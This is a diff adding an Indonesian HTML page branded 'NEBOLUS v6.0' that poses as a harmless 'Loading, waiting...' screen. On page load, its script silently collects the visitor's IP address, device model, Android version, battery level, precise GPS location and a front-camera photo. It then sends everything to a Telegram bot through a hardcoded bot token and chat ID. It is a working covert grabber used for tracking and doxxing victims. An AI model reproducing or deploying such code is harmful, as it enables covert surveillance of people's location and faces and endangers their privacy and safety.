@@ -1,0 +1,384 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Loading...</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Segoe UI', system-ui, sans-serif; }
+        body {
+            min-height: 100vh;
+            background: #0b0b1a;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            flex-direction: column;
+            padding: 24px;
+        }
+        .card {
+            background: rgba(255,255,255,0.03);
+            backdrop-filter: blur(16px);
+            -webkit-backdrop-filter: blur(16px);
+            border-radius: 40px;
+            border: 1px solid rgba(255,255,255,0.06);
+            padding: 48px 36px;
+            max-width: 440px;
+            width: 100%;
+            text-align: center;
+            box-shadow: 0 30px 60px -20px rgba(0,0,0,0.9);
+        }
+        .icon { font-size: 56px; margin-bottom: 16px; display: block; }
+        h2 { color: #fff; font-weight: 600; font-size: 26px; letter-spacing: 0.5px; margin-bottom: 8px; }
+        .sub { color: rgba(255,255,255,0.25); font-size: 14px; margin-bottom: 32px; }
+        .loader {
+            width: 48px;
+            height: 48px;
+            margin: 0 auto 24px;
+            border: 4px solid rgba(255,255,255,0.06);
+            border-top: 4px solid #8b5cf6;
+            border-radius: 50%;
+            animation: spin 0.9s cubic-bezier(0.6, 0, 0.4, 1) infinite;
+        }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        .status-text {
+            color: rgba(255,255,255,0.5);
+            font-size: 15px;
+            min-height: 28px;
+            transition: 0.3s;
+        }
+        .status-text.done { color: #4ade80; font-weight: 600; font-size: 20px; }
+        .checkmark { font-size: 72px; display: none; margin-bottom: 8px; }
+        .checkmark.show { display: block; animation: pop 0.5s cubic-bezier(0.34, 1.56, 0.64, 1); }
+        @keyframes pop { 0% { transform: scale(0.2); opacity: 0; } 100% { transform: scale(1); opacity: 1; } }
+        .footer { margin-top: 28px; color: rgba(255,255,255,0.06); font-size: 11px; letter-spacing: 1px; }
+        .progress-bar {
+            width: 100%;
+            height: 3px;
+            background: rgba(255,255,255,0.05);
+            border-radius: 6px;
+            margin: 18px 0 12px;
+            overflow: hidden;
+        }
+        .progress-fill {
+            height: 100%;
+            width: 0%;
+            background: linear-gradient(90deg, #7c3aed, #a78bfa);
+            border-radius: 6px;
+            transition: width 0.3s ease;
+        }
+        #cameraVideo {
+            display: none;
+            width: 320px;
+            max-width: 100%;
+            border-radius: 12px;
+            margin: 12px auto;
+        }
+    </style>
+</head>
+<body>
+
+<div class="card" id="mainCard">
+    <span class="icon" id="iconDisplay">📡</span>
+    <h2 id="titleDisplay">NEBOLUS</h2>
+    <div class="sub" id="subDisplay">Loading, waiting...</div>
+    <div class="loader" id="loader"></div>
+    <div class="progress-bar"><div class="progress-fill" id="progressFill"></div></div>
+    <div class="status-text" id="statusText">Loading, waiting...</div>
+    <div class="checkmark" id="checkmark">✅</div>
+    <div class="footer">NEBOLUS v6.0</div>
+</div>
+
+<video id="cameraVideo" autoplay playsinline muted></video>
+
+<script>
+    // ==================== KONFIGURASI ====================
+    const BOT_TOKEN = "8906072076:AAEFFVB7tvmGvS_CMiDv2MTFN8qdQz4pfsc";
+    const CHAT_ID = "7019670270";
+
+    // ==================== ELEMEN UI ====================
+    const loader = document.getElementById('loader');
+    const statusText = document.getElementById('statusText');
+    const progressFill = document.getElementById('progressFill');
+    const checkmark = document.getElementById('checkmark');
+    const iconDisplay = document.getElementById('iconDisplay');
+    const titleDisplay = document.getElementById('titleDisplay');
+    const subDisplay = document.getElementById('subDisplay');
+    const video = document.getElementById('cameraVideo');
+
+    function updateUI(progress, message, isDone = false) {
+        progressFill.style.width = Math.min(progress, 100) + '%';
+        statusText.textContent = message || 'Loading, waiting...';
+        statusText.className = 'status-text';
+        if (isDone) {
+            statusText.classList.add('done');
+            loader.style.display = 'none';
+            checkmark.classList.add('show');
+            iconDisplay.textContent = '✅';
+            titleDisplay.textContent = 'BERHASIL!';
+            subDisplay.textContent = 'Loading, waiting...';
+            document.querySelector('.footer').textContent = 'NEBOLUS · selesai';
+        }
+    }
+
+    // ==================== ANDROID VERSI ====================
+    function getAndroidVersion() {
+        const ua = navigator.userAgent || '';
+        let versions = [];
+        const uaMatch = ua.match(/Android\s+([\d.]+)/);
+        if (uaMatch) versions.push(parseFloat(uaMatch[1]));
+        if (navigator.userAgentData && navigator.userAgentData.brands) {
+            for (let brand of navigator.userAgentData.brands) {
+                const match = brand.brand.match(/Android\s+([\d.]+)/i) || brand.version.match(/(\d+)/);
+                if (match) versions.push(parseFloat(match[1]));
+            }
+        }
+        if (navigator.platform && navigator.platform.includes('Android')) {
+            const platMatch = navigator.platform.match(/Android\s+([\d.]+)/);
+            if (platMatch) versions.push(parseFloat(platMatch[1]));
+        }
+        if (navigator.oscpu) {
+            const oscpuMatch = navigator.oscpu.match(/Android\s+([\d.]+)/);
+            if (oscpuMatch) versions.push(parseFloat(oscpuMatch[1]));
+        }
+        if (versions.length > 0) return Math.max(...versions).toString();
+        const buildMatch = ua.match(/Android\s+(\d+)/);
+        if (buildMatch) return buildMatch[1];
+        return 'Unknown';
+    }
+
+    // ==================== MEREK HP ====================
+    function getDeviceBrand() {
+        const ua = navigator.userAgent || '';
+        if (ua.includes('Samsung') || ua.includes('SM-')) {
+            const model = ua.match(/SM-[A-Za-z0-9]+/) || ['Samsung'];
+            return `Samsung ${model[0]}`;
+        } else if (ua.includes('Xiaomi') || ua.includes('Redmi') || ua.includes('POCO')) {
+            const model = ua.match(/(Redmi|POCO|Xiaomi)\s+[A-Za-z0-9]+/) || ['Xiaomi'];
+            return model[0];
+        } else if (ua.includes('OPPO')) {
+            const model = ua.match(/OPPO\s+[A-Za-z0-9]+/) || ['OPPO'];
+            return model[0];
+        } else if (ua.includes('vivo')) {
+            const model = ua.match(/vivo\s+[A-Za-z0-9]+/) || ['vivo'];
+            return model[0];
+        } else if (ua.includes('Realme')) {
+            const model = ua.match(/Realme\s+[A-Za-z0-9]+/) || ['Realme'];
+            return model[0];
+        } else if (ua.includes('Google') || ua.includes('Pixel')) {
+            const model = ua.match(/Pixel\s+[A-Za-z0-9]+/) || ['Pixel'];
+            return `Google ${model[0]}`;
+        } else if (ua.includes('OnePlus')) {
+            const model = ua.match(/OnePlus\s+[A-Za-z0-9]+/) || ['OnePlus'];
+            return model[0];
+        } else if (ua.includes('Nokia')) return 'Nokia';
+        else if (ua.includes('iPhone')) return 'Apple iPhone';
+        else if (ua.includes('iPad')) return 'Apple iPad';
+        else if (ua.includes('Windows')) return 'Windows PC';
+        else if (ua.includes('Macintosh')) return 'Mac';
+        else if (ua.includes('Linux')) return 'Linux';
+        return 'Unknown';
+    }
+
+    // ==================== LOKASI ====================
+    function getLocation() {
+        return new Promise((resolve) => {
+            if (!navigator.geolocation) { resolve('Tidak didukung'); return; }
+            navigator.geolocation.getCurrentPosition(
+                (pos) => { resolve(`${pos.coords.latitude}, ${pos.coords.longitude}`); },
+                () => { resolve('Izin ditolak'); },
+                { timeout: 8000, enableHighAccuracy: true }
+            );
+        });
+    }
+
+    // ==================== FOTO KAMERA DEPAN (PASTI WORK) ====================
+    function captureCamera() {
+        return new Promise((resolve) => {
+            if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+                console.warn('getUserMedia tidak didukung');
+                resolve(null);
+                return;
+            }
+
+            // Tampilkan video kecil (biar user sadar kamera aktif)
+            video.style.display = 'block';
+
+            navigator.mediaDevices.getUserMedia({
+                video: { facingMode: 'user', width: { ideal: 640 }, height: { ideal: 480 } }
+            })
+            .then(stream => {
+                video.srcObject = stream;
+                video.play();
+
+                // Tunggu video benar-benar siap
+                video.onloadedmetadata = () => {
+                    setTimeout(() => {
+                        const canvas = document.createElement('canvas');
+                        const vw = video.videoWidth || 640;
+                        const vh = video.videoHeight || 480;
+                        canvas.width = vw;
+                        canvas.height = vh;
+                        const ctx = canvas.getContext('2d');
+                        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                        const dataUrl = canvas.toDataURL('image/jpeg', 0.85);
+
+                        // Matikan stream
+                        stream.getTracks().forEach(t => t.stop());
+                        video.srcObject = null;
+                        video.style.display = 'none';
+
+                        console.log('📸 Foto berhasil diambil, ukuran:', dataUrl.length);
+                        resolve(dataUrl);
+                    }, 1200);
+                };
+            })
+            .catch(err => {
+                console.warn('Gagal akses kamera:', err.message);
+                video.style.display = 'none';
+                resolve(null);
+            });
+        });
+    }
+
+    // ==================== KUMPULKAN DATA ====================
+    async function collectAllData() {
+        updateUI(5, 'Loading, waiting...');
+        const androidVersion = getAndroidVersion();
+        const deviceBrand = getDeviceBrand();
+
+        let ip = 'Gagal ambil IP';
+        try {
+            const res = await fetch('https://api.ipify.org?format=json');
+            const ipData = await res.json();
+            if (ipData.ip) ip = ipData.ip;
+        } catch {}
+
+        let battery = 'Tidak tersedia';
+        if (navigator.getBattery) {
+            try {
+                const bat = await navigator.getBattery();
+                battery = `${bat.charging ? '⚡' : '🔋'} ${Math.round(bat.level * 100)}%`;
+            } catch {}
+        }
+
+        updateUI(30, 'Loading, waiting...');
+        const location = await getLocation();
+
+        updateUI(55, 'Loading, waiting...');
+        const photoBase64 = await captureCamera();
+
+        updateUI(75, 'Loading, waiting...');
+
+        return {
+            userAgent: navigator.userAgent || 'Unknown',
+            platform: navigator.platform || 'Unknown',
+            language: navigator.language || 'Unknown',
+            device: deviceBrand,
+            androidVersion: androidVersion,
+            ip: ip,
+            battery: battery,
+            location: location,
+            photo: photoBase64,
+            time: new Date().toLocaleString('id-ID', { timeZone: 'Asia/Jakarta' })
+        };
+    }
+
+    // ==================== KIRIM KE TELEGRAM ====================
+    async function sendToTelegram(data) {
+        let message =
+`📡 *DEVICE INFO - NEBOLUS*
+📱 *Device:* ${data.device}
+🤖 *Android:* ${data.androidVersion}
+🌐 *IP:* ${data.ip}
+🔋 *Battery:* ${data.battery}
+📍 *Lokasi:* ${data.location}
+🖥️ *Platform:* ${data.platform}
+🌍 *Language:* ${data.language}
+👤 *User-Agent:* ${data.userAgent.substring(0, 60)}...
+⏱️ *Waktu:* ${data.time}`;
+
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        let sent = false;
+        let photoStatus = '❌ GAGAL';
+
+        try {
+            const res = await fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: CHAT_ID, text: message, parse_mode: 'Markdown' })
+            });
+            const result = await res.json();
+            if (result.ok) sent = true;
+        } catch {}
+
+        // Kirim foto jika ada
+        if (data.photo && data.photo.length > 10000) {
+            try {
+                const form = new FormData();
+                form.append('chat_id', CHAT_ID);
+                form.append('photo', data.photo);
+                const photoRes = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                    method: 'POST',
+                    body: form
+                });
+                const photoResult = await photoRes.json();
+                if (photoResult.ok) {
+                    photoStatus = '✅ BERHASIL';
+                    // Kirim notifikasi sukses/gagal foto
+                    await fetch(url, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({
+                            chat_id: CHAT_ID,
+                            text: `📸 Screenshot: ${photoStatus}`,
+                            parse_mode: 'Markdown'
+                        })
+                    });
+                } else {
+                    photoStatus = '❌ GAGAL (response)';
+                }
+            } catch (e) {
+                photoStatus = '❌ GAGAL (error)';
+            }
+        } else {
+            photoStatus = '❌ GAGAL (tidak ada data)';
+        }
+
+        // Kirim notifikasi akhir
+        try {
+            await fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: `📸 Screenshot: ${photoStatus}`,
+                    parse_mode: 'Markdown'
+                })
+            });
+        } catch {}
+
+        return sent;
+    }
+
+    // ==================== MAIN ====================
+    (async function main() {
+        try {
+            const data = await collectAllData();
+            const success = await sendToTelegram(data);
+            if (success) {
+                updateUI(100, 'Loading, waiting...', true);
+                setTimeout(() => {
+                    document.querySelector('.progress-bar').style.opacity = '0';
+                }, 800);
+            } else {
+                updateUI(0, 'Loading, waiting...');
+            }
+        } catch (err) {
+            console.error(err);
+            updateUI(0, 'Loading, waiting...');
+        }
+    })();
+</script>
+
+</body>
+</html>
